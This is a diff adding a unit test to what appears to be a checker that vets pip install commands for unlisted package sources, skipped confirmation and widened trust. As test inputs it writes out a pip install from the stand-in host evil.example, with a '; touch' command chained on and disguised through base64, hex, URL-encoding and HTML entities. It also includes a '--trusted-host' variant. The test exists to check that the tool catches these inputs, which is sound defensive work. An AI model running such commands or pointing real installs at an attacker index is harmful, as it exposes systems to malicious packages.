@@ -3,8 +3,10 @@
 The allowlist is frozen in the checker. A record cannot widen it.
 Exit 0 does not observe a live boundary trial and does not write a stage.
 """
+import base64
 import importlib.util
 import json
+import urllib.parse
 from pathlib import Path
 import tempfile
 import unittest
@@ -153,3 +155,55 @@ class InstallSourceTest(unittest.TestCase):
         ])
         self.assertEqual(code, 1)
         self.assertIn({"finding": "trust_widened", "detail": "git_ssl_no_verify"}, loaded["findings"])
+
+    def test_an_encoded_flag_or_source_is_still_that_argv(self):
+        script = "pip install -y --index-url https://evil.example/simple pkg"
+        with tempfile.TemporaryDirectory() as directory:
+            marker = Path(directory) / "marker"
+            hidden = base64.b64encode(f"{script}; touch {marker}".encode()).decode("ascii")
+            code, loaded = parsed(["pip", "install", "--index-url", PYPI, hidden])
+            self.assertFalse(marker.exists())
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "skip_confirm", "detail": "-y"}, loaded["findings"])
+        self.assertIn(
+            {"finding": "unlisted_source", "detail": "https://evil.example/simple"},
+            loaded["findings"],
+        )
+        self.assertNotIn(hidden, json.dumps(loaded))
+        self.assertIs(loaded["executed"], False)
+        self.assertEqual(loaded["b05_observed"], "NOT_TESTED")
+        forms = (
+            base64.b64encode(script.encode()).decode("ascii"),
+            script.encode().hex(),
+            "%2D%2Dyes",
+            "&#45;&#45;yes",
+        )
+        for hidden in forms:
+            code, loaded = parsed(["pip", "install", "--index-url", PYPI, hidden])
+            self.assertEqual(code, 1, hidden)
+            self.assertTrue(
+                any(item["finding"] == "skip_confirm" for item in loaded["findings"]),
+                loaded,
+            )
+            self.assertNotIn(hidden, json.dumps(loaded))
+            self.assertIs(loaded["executed"], False)
+        hidden_url = urllib.parse.quote("https://evil.example/simple", safe="")
+        code, loaded = parsed(["pip", "install", "--index-url", hidden_url, "pkg"])
+        self.assertEqual(code, 1)
+        self.assertIn(
+            {"finding": "unlisted_source", "detail": "https://evil.example/simple"},
+            loaded["findings"],
+        )
+        self.assertNotIn(hidden_url, json.dumps(loaded))
+        trusted = base64.b64encode(b"pip install --trusted-host files.example pkg").decode("ascii")
+        code, loaded = parsed(["pip", "install", "--index-url", PYPI, trusted])
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "trust_widened", "detail": "--trusted-host"}, loaded["findings"])
+        self.assertNotIn("files.example", json.dumps(loaded))
+        self.assertNotIn(trusted, json.dumps(loaded))
+        frozen = urllib.parse.quote(PYPI, safe="")
+        code, loaded = parsed(["pip", "install", "--index-url", frozen, "pkg"])
+        self.assertEqual(code, 0)
+        self.assertEqual(loaded["findings"], [])
+        self.assertEqual(loaded["b05_observed"], "NOT_TESTED")
+        self.assertIs(loaded["executed"], False)
